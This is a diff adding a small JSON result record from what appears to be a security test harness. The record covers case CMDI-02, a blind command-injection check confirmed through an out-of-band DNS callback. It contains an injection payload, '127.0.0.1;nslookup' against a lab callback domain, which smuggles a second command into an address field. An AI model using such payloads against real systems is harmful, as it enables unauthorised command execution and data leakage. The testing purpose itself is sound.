@@ -1,0 +1,15 @@
+{
+  "case": "CMDI-02",
+  "ok": true,
+  "expect": "blind_oast_sink_received",
+  "got": "hit=True sink_before=0 sink_after=2",
+  "extra": {
+    "marker": "aiasb61da4ab0ba5",
+    "payload": "127.0.0.1;nslookup aiasb61da4ab0ba5.oast.aias.lab",
+    "new_sink_entries": [
+      "127.0.0.1",
+      "aiasb61da4ab0ba5.oast.aias.lab"
+    ],
+    "sink_size": 2
+  }
+}
